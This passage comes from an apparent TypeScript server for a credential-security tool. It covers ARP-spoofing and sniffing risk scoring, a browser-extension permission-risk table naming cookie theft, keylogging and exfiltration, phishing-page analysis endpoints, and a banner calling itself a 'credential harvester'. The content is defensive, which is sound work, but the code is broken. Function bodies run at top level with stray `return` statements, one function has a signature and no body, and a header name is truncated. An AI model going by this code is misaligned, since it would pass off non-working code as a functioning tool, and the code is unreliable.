+  1419→  1419→  );
+  1420→  1420→  
+  1421→  1421→  if (gatewayEntries.length === 0) {
+  1422→  1422→    indicators.push("Gateway MAC not found in ARP table - possible ARP spoofing");
+  1423→  1423→    sniffingRisk = sniffingRisk === "low" ? "medium" : sniffingRisk;
+  1424→  1424→  } else if (gatewayEntries.length > 1) {
+  1425→  1425→    indicators.push("Multiple IPs claiming same MAC as gateway - ARP anomaly detected");
+  1426→  1426→    sniffingRisk = "high";
+  1427→  1427→  }
+  1428→  1428→}
+  1429→  1429→
+  1430→  1430→// Upgrade risk if vulnerable protocols present
+  1431→  1431→if (vulnerableProtocols.length >= 3) {
+  1432→  1432→  sniffingRisk = "critical";
+  1433→  1433→} else if (vulnerableProtocols.length >= 1) {
+  1434→  1434→  sniffingRisk = sniffingRisk === "low" ? "medium" : sniffingRisk;
+  1435→  1435→}
+  1436→  1436→
+  1437→  1437→const recommendations: string[] = [];
+  1438→  1438→if (vulnerableProtocols.length > 0) {
+  1439→  1439→  recommendations.push(`Disable/migrate these protocols: ${vulnerableProtocols.join(", ")}`);
+  1440→  1440→}
+  1441→  1441→recommendations.push("Enable TLS 1.3 for all communications");
+  1442→  1442→recommendations.push("Use VPN on any untrusted network");
+  1443→  1443→if (networkContext.networkType === "public_wifi") {
+  1444→  1444→  recommendations.push("Avoid accessing sensitive accounts on public WiFi");
+  1445→  1445→  recommendations.push("Use mobile data hotspot as alternative");
+  1446→  1446→}
+  1447→  1447→
+  1448→  1448→return {
+  1449→  1449→  sniffingRisk,
+  1450→  1450→  vulnerableProtocols,
+  1451→  1451→  recommendations,
+  1452→  1452→  indicators
+  1453→  1453→};
+  1454→  1454→
+  1455→  1455→/**
+  1456→  1456→ * Browser extension threat analysis
+  1457→  1457→ */
+  1458→  1458→function analyzeExtensionThreat(extensionInfo: {
+  1459→  1459→  name: string;
+  1460→  1460→  permissions: string[];
+  1461→  1461→  hasBackgroundScript: boolean;
+  1462→  1462→  accessesCookies: boolean;
+  1463→  1463→  accessesAllUrls: boolean;
+  1464→  1464→  hasWebRequest: boolean;
+  1465→  1465→  publisher?: string;
+  1466→  1466→  rating?: number;
+  1467→  1467→  reviewCount?: number;
+  1468→  1468→}): {
+  1469→  1469→  threatLevel: "malicious" | "suspicious" | "caution" | "safe";
+  1470→  1470→  riskFactors: ExtensionRiskFactor[];
+  1471→  1471→  recommendations: string[];
+  1472→  1472→}
+  1473→  1473→
+  1474→  1474→interface ExtensionRiskFactor {
+  1475→  1475→  permission: string;
+  1476→  1476→  risk: "critical" | "high" | "medium" | "low";
+  1477→  1477→  reason: string;
+  1478→  1478→}
+  1479→  1479→
+  1480→  1480→const riskFactors: ExtensionRiskFactor[] = [];
+  1481→  1481→
+  1482→  1482→// Permission-based risk assessment
+  1483→  1483→const dangerousPermissions: Record<string, { risk: "critical" | "high" | "medium" | "low"; reason: string }> = {
+  1484→  1484→  "<all_urls>": { risk: "critical", reason: "Can read/modify ALL website content including credentials" },
+  1485→  1485→  "cookies": { risk: "critical", reason: "Can steal session cookies for account takeover" },
+  1486→  1486→  "webRequest": { risk: "high", reason: "Can intercept and modify all network requests" },
+  1487→  1487→  "webRequestBlocking": { risk: "high", reason: "Can block/modify requests, potential MITM" },
+  1488→  1488→  "webNavigation": { risk: "medium", reason: "Can track browsing history and habits" },
+  1489→  1489→  "tabs": { risk: "medium", reason: "Can read tab URLs including those with sensitive data" },
+  1490→  1490→  "history": { risk: "medium", reason: "Can read entire browsing history" },
+  1491→  1491→  "keyboard": { risk: "critical", reason: "Keylogging capability - captures all typed text" },
+  1492→  1492→  "clipboardRead": { risk: "high", reason: "Can read clipboard (password managers copy to clipboard)" },
+  1493→  1493→  "clipboardWrite": { risk: "medium", reason: "Can modify clipboard for injection attacks" },
+  1494→  1494→  "debugger": { risk: "high", reason: "Can debug pages, access all variables and DOM" },
+  1495→  1495→  "nativeMessaging": { risk: "medium", reason: "Can communicate with native apps (potential escape)" }
+  1496→  1496→};
+  1497→  1497→
+  1498→  1498→extensionInfo.permissions.forEach(perm => {
+  1499→  1499→  const permUpper = perm.toUpperCase();
+  1500→  1500→  const dangerInfo = dangerousPermissions[perm] || dangerousPermissions[permUpper];
+  1501→  1501→  
+  1502→  1502→  if (dangerInfo) {
+  1503→  1503→    riskFactors.push({
+  1504→  1504→      permission: perm,
+  1505→  1505→      risk: dangerInfo.risk,
+  1506→  1506→      reason: dangerInfo.reason
+  1507→  1507→    });
+  1508→  1508→  }
+  1509→  1509→});
+  1510→  1510→
+  1511→  1511→// Behavioral indicators
+  1512→  1512→if (extensionInfo.accessesAllUrls && extensionInfo.accessesCookies) {
+  1513→  1513→  riskFactors.push({
+  1514→  1514→    permission: "Combination: <all_urls> + cookies",
+  1515→  1515→    risk: "critical",
+  1516→  1516→    reason: "This combination allows complete credential theft from any website"
+  1517→  1517→  });
+  1518→  1518→}
+  1519→  1519→
+  1520→  1520→if (extensionInfo.hasWebRequest && extensionInfo.hasBackgroundScript) {
+  1521→  1521→  riskFactors.push({
+  1522→  1522→    permission: "Combination: webRequest + background script",
+  1523→  1523→    risk: "high",
+  1524→  1524→    reason: "Can silently intercept and exfiltrate data"
+  1525→  1525→  });
+  1526→  1526→}
+  1527→  1527→
+  1528→  1528→// Publisher trust assessment
+  1529→  1529→if (extensionInfo.publisher) {
+  1530→  1530→  const knownPublishers = ["google", "mozilla", "microsoft", "mozilla foundation"];
+  1531→  1531→  const isTrusted = knownPublishers.some(p => 
+  1532→  1532→    extensionInfo.publisher!.toLowerCase().includes(p)
+  1533→  1533→  );
+  1534→  1534→  
+  1535→  1535→  if (!isTrusted && riskFactors.filter(r => r.risk === "critical").length > 0) {
+  1536→  1536→    riskFactors.push({
+  1537→  1537→      permission: "Publisher Trust",
+  1538→  1538→      risk: "high",
+  1539→  1539→      reason: `Unknown publisher "${extensionInfo.publisher}" with dangerous permissions`
+  1540→  1540→    });
+  1541→  1541→  }
+  1542→  1542→}
+  1543→  1543→
+  1544→  1544→// Rating assessment
+  1545→  1545→if (extensionInfo.rating !== undefined && extensionInfo.rating < 3 && extensionInfo.reviewCount > 100) {
+  1546→  1546→  riskFactors.push({
+  1547→  1547→    permission: "User Reviews",
+  1548→  1548→    risk: "medium",
+  1549→  1549→    reason: `Low rating (${extensionInfo.rating}/5) with significant review count suggests issues`
+  1550→  1550→  });
+  1551→  1551→}
+  1552→  1552→
+  1553→  1553→// Determine overall threat level
+  1554→  1554→const criticalCount = riskFactors.filter(r => r.risk === "critical").length;
+  1555→  1555→const highCount = riskFactors.filter(r => r.risk === "high").length;
+  1556→  1556→
+  1557→  1557→let threatLevel: "malicious" | "suspicious" | "caution" | "safe";
+  1558→  1558→if (criticalCount >= 2 || (criticalCount >= 1 && highCount >= 2)) {
+  1559→  1559→  threatLevel = "malicious";
+  1560→  1560→} else if (criticalCount >= 1 || highCount >= 3) {
+  1561→  1561→  threatLevel = "suspicious";
+  1562→  1562→} else if (highCount >= 1 || riskFactors.length >= 3) {
+  1563→  1563→  threatLevel = "caution";
+  1564→  1564→} else {
+  1565→  1565→  threatLevel = "safe";
+  1566→  1566→}
+  1567→  1567→
+  1568→  1568→const recommendations: string[] = [];
+  1569→  1569→if (threatLevel !== "safe") {
+  1570→  1570→  recommendations.push("Remove this extension immediately if threat level is 'malicious' or 'suspicious'");
+  1571→  1571→  recommendations.push("Review the exact permissions requested vs. functionality needed");
+  1572→  1572→  recommendations.push("Check extension source code if available (Chrome Web Store Source)");
+  1573→  1573→  recommendations.push("Consider alternatives with fewer permissions");
+  1574→  1574→}
+  1575→  1575→if (threatLevel === "safe" && riskFactors.length > 0) {
+  1576→  1576→  recommendations.push("Extension appears safe but monitor for permission updates");
+  1577→  1577→}
+  1578→  1578→
+  1579→  1579→return {
+  1580→  1580→  threatLevel,
+  1581→  1581→  riskFactors,
+  1582→  1582→  recommendations
+  1583→  1583→};
+  1584→  1584→
+  1585→  1585→// NEW API ENDPOINTS FOR CREDENTIAL HARVESTING ANALYSIS
+  1586→  1586→
+  1587→  1587→app.get('/api/harvesting/techniques', (c) => {
+  1588→  1588→  if (!checkAuth(c)) {
+  1589→  1589→    return c.json({ error: 'Authentication required' }, 401);
+  1590→  1590→  }
+  1591→  1591→  
+  1592→  1592→  return c.json({
+  1593→  1593→    success: true,
+  1594→  1594→    techniques: harvestingTechniques,
+  1595→  1595→    categories: [...new Set(harvestingTechniques.map(t => t.category))]
+  1596→  1596→  });
+  1597→  1597→});
+  1598→  1598→
+  1599→  1599→app.get('/api/harvesting/techniques/:category', (c) => {
+  1600→  1600→  if (!checkAuth(c)) {
+  1601→  1601→    return c.json({ error: 'Authentication required' }, 401);
+  1602→  1602→  }
+  1603→  1603→  
+  1604→  1604→  const category = c.req.param('category');
+  1605→  1605→  const filtered = harvestingTechniques.filter(t => t.category === category);
+  1606→  1606→  
+  1607→  1607→  if (filtered.length === 0) {
+  1608→  1608→    return c.json({ 
+  1609→  1609→      error: 'Category not found', 
+  1610→  1610→      availableCategories: [...new Set(harvestingTechniques.map(t => t.category))] 
+  1611→  1611→    }, { status: 404 });
+  1612→  1612→  }
+  1613→  1613→  
+  1614→  1614→  return c.json({ success: true, techniques: filtered });
+  1615→  1615→});
+  1616→  1616→
+  1617→  1617→app.post('/api/analyze/phishing-page', async (c) => {
+  1618→  1618→  if (!checkAuth(c)) {
+  1619→  1619→    return c.json({ error: 'Authentication required' }, 401);
+  1620→  1620→  }
+  1621→  1621→  
+  1622→  1622→  try {
+  1623→  1623→    const body = await c.req.json() as {
+  1624→  1624→      url?: string;
+  1625→  1625→      html?: string;
+  1626→  1626→      formAction?: string;
+  1627→  1627→      hasPasswordInput?: boolean;
+  1628→  1628→      externalScripts?: string[];
+  1629→  1629→      redirectsTo?: string;
+  1630→  1630→    };
+  1631→  1631→    
+  1632→  1632→    const result = analyzePhishingPage(body);
+  1633→  1633→    
+  1634→  1634→    logger.audit('Phishing page analyzed', {
+  1635→  1635→      action: 'ANALYZE_PHISHING_PAGE',
+  1636→  1636→      resource: 'phishing-analysis',
+  1637→  1637→      ip: c.req.header('X-Forwarded-'),
+  1638→  1638→      success: true,
+  1639→  1639→      details: { 
+  1640→  1640→        url: body.url, 
+  1641→  1641→        isSuspicious: result.isSuspicious,
+  1642→  1642→        riskScore: result.riskScore
+  1643→  1643→      }
+  1644→  1644→    });
+  1645→  1645→    
+  1646→  1646→    return c.json({ success: true, analysis: result });
+  1647→  1647→  } catch (error: any) {
+  1648→  1648→    logger.error('Phishing analysis failed', error);
+  1649→  1649→    return c.json({ error: error.message }, 500);
+  1650→  1650→  }
+  1651→  1651→});
+  1652→  1652→
+  1653→  1653→app.post('/api/analyze/sniffing-risk', async (c) => {
+  1654→  1654→  if (!checkAuth(c)) {
+  1655→  1655→    return c.json({ error: 'Authentication required' }, 401);
+  1656→  1656→  }
+  1657→  1657→  
+  1658→  1658→  try {
+  1659→  1659→    const body = await c.req.json() as {
+  1660→  1660→      networkType: "public_wifi" | "corporate" | "home" | "unknown";
+  1661→  1661→      encryptionEnabled: boolean;
+  1662→  1662→      protocolUsage: string[];
+  1663→  1663→      arpTable?: Array<{ip: string; mac: string}>;
+  1664→  1664→      gatewayMAC?: string;
+  1665→  1665→    };
+  1666→  1666→    
+  1667→  1667→    const result = analyzeSniffingIndicators(body);
+  1668→  1668→    
+  1669→  1669→    return c.json({ success: true, analysis: result });
+  1670→  1670→  } catch (error: any) {
+  1671→  1671→    logger.error('Sniffing risk analysis failed', error);
+  1672→  1672→    return c.json({ error: error.message }, 500);
+  1673→  1673→  }
+  1674→  1674→});
+  1675→  1675→
+  1676→  1676→app.post('/api/analyze/extension-threat', async (c) => {
+  1677→  1677→  if (!checkAuth(c)) {
+  1678→  1678→    return c.json({ error: 'Authentication required' }, 401);
+  1679→  1679→  }
+  1680→  1680→  
+  1681→  1681→  try {
+  1682→  1682→    const body = await c.req.json() as {
+  1683→  1683→      name: string;
+  1684→  1684→      permissions: string[];
+  1685→  1685→      hasBackgroundScript: boolean;
+  1686→  1686→      accessesCookies: boolean;
+  1687→  1687→      accessesAllUrls: boolean;
+  1688→  1688→      hasWebRequest: boolean;
+  1689→  1689→      publisher?: string;
+  1690→  1690→      rating?: number;
+  1691→  1691→      reviewCount?: number;
+  1692→  1692→    };
+  1693→  1693→    
+  1694→  1694→    const result = analyzeExtensionThreat(body);
+  1695→  1695→    
+  1696→  1696→    return c.json({ success: true, analysis: result });
+  1697→  1697→  } catch (error: any) {
+  1698→  1698→    logger.error('Extension threat analysis failed', error);
+  1699→  1699→    return c.json({ error: error.message }, 500);
+  1700→  1700→  }
+  1701→  1701→});
+  1702→  1702→
+  1703→  1703→app.get('/api/protection/mechanisms', (c) => {
+  1704→  1704→  if (!checkAuth(c)) {
+  1705→  1705→    return c.json({ error: 'Authentication required' }, 401);
+  1706→  1706→  }
+  1707→  1707→  
+  1708→  1708→  return c.json({
+  1709→  1709→    success: true,
+  1710→  1710→    protectionMechanisms: {
+  1711→  1711→      userEducation: {
+  1712→  1712→        title: "User Security Awareness Training",
+  1713→  1713→        effectiveness: "Medium",
+  1714→  1714→        implementation: [
+  1715→  1715→          "Regular phishing simulation exercises",
+  1716→  1716→          "Security awareness newsletters",
+  1717→  1717→          "Interactive training modules",
+  1718→  1718→          "Incident reporting procedures"
+  1719→  1719→        ]
+  1720→  1720→      },
+  1721→  1721→      technicalControls: {
+  1722→  1722→        title: "Technical Prevention Measures",
+  1723→  1723→        effectiveness: "High",
+  1724→  1724→        implementation: [
+  1725→  1725→          "Multi-Factor Authentication (MFA/TOTP/FIDO2)",
+  1726→  1726→          "Email authentication (SPF/DKIM/DMARC)",
+  1727→  1727→          "Web filtering and URL categorization",
+  1728→  1728→          "Endpoint detection and response (EDR)",
+  1729→  1729→          "DNS filtering (Quad9, OpenDNS)"
+  1730→  1730→        ]
+  1731→  1731→      },
+  1732→  1732→      networkSecurity: {
+  1733→  1733→        title: "Network-Level Protections",
+  1734→  1734→        effectiveness: "High",
+  1735→  1735→        implementation: [
+  1736→  1736→          "TLS 1.3 enforcement for all web traffic",
+  1737→  1737→          "HSTS preloading",
+  1738→  1738→          "Certificate pinning for critical sites",
+  1739→  1739→          "Network segmentation and microsegmentation",
+  1740→  1740→          "802.1X for network access control"
+  1741→  1741→        ]
+  1742→  1742→      },
+  1743→  1743→      monitoring: {
+  1744→  1744→        title: "Detection and Monitoring",
+  1745→  1745→        effectiveness: "High",
+  1746→  1746→        implementation: [
+  1747→  1747→          "SIEM integration for credential abuse detection",
+  1748→  1748→          "UEBA (User Behavior Analytics)",
+  1749→  1749→          "Impossible travel detection",
+  1750→  1750→          "Credential stuffing rate limiting",
+  1751→  1751→          "Dark web monitoring for breached credentials"
+  1752→  1752→        ]
+  1753→  1753→      },
+  1754→  1754→      passwordPolicies: {
+  1755→  1755→        title: "Password Security Policies",
+  1756→  1756→        effectiveness: "Medium-High",
+  1757→  1757→        implementation: [
+  1758→  1758→          "Minimum 12+ character length requirement",
+  1759→  1759→          "Banned password lists (haveibeenpwned integration)",
+  1760→  1760→          "Password manager mandate/enforcement",
+  1761→  1761→          "Regular forced rotation (controversial but common)",
+  1762→  1762→          "Passphrase support for better usability"
+  1763→  1763→        ]
+  1764→  1764→      }
+  1765→  1765→    }
+  1766→  1766→  });
+  1767→  1767→});
+  1768→  1768→
+  1769→  1769→// ============================================================================
+  1770→  1770→// START SERVER
+  1771→  1771→// ============================================================================
+  1772→  1772→
+  1773→  1773→console.log(`
+  1774→  1774→╔═══════════════════════════════════════════════════════════════╗
+  1775→  1775→║                                                               ║
+  1776→  1776→║   🔐 SECURITI CREDENTIAL HARVESTER (REAL)                    ║
+  1777→  1777→║   ─────────────────────────────                               ║
+  1778→  1778→║   Password & Credential Security Testing                       ║
+  1779→  1779→║                                                               ║
+  1780→  1780→║   ⚠️  For AUTHORIZED security testing only!            ⚠️   ║
+  1781→  1781→║                                                               ║
+  1782→  1782→║   Features:                                                   ║
+  1783→  1783→║   • Real Entropy Calculation                                   ║
+  1784→  1784→║   • Have I Been Pwned Integration                             ║
+  1785→  1785→║   • K-Anonymity Privacy Preserving                            ║
+  1786→  1786→║   • Hash Cracking Speed Estimates                             ║
+  1787→  1787→║   • Pattern Detection                                          ║
+  1788→  1788→║   • Crack Time Estimation                                    ║
+  1789→  1789→║   • Credential Stuffing Risk Assessment                      ║
+  1790→  1790→║   • Credential Harvesting Technique Analysis (NEW)           ║
+  1791→  1791→║   • Phishing Page Structure Detection (NEW)                   ║
+  1792→  1792→║   • Network Sniffing Risk Analysis (NEW)                      ║
+  1793→  1793→║   • Browser Extension Threat Analysis (NEW)                  ║
+  1794→  1794→║   • Protection Mechanisms Reference (NEW)                    ║
+  1795→  1795→║   • Authentication Required                                   ║
+  1796→  1796→║   • Full Audit Logging                                        ║
+  1797→  1797→║                                                               ║
+  1798→  1798→║   Port: ${PORT}                                                  ║
+  1799→  1799→║   Status: Running ✅                                          ║
+  1800→  1800→║                                                               ║
+  1801→  1801→╚═══════════════════════════════════════════════════════════════╝
+  1802→  1802→`);
+  1803→  1803→
+  1804→  1804→logger.info('Credential Harvester started', { port: PORT, mode: 'REAL' });
+  1805→  1805→
+  1806→  1806→export default {
+  1807→  1807→  port: PORT,
+  1808→  1808→  fetch: app.fetch
+  1809→  1809→};
+  1810→  1810→
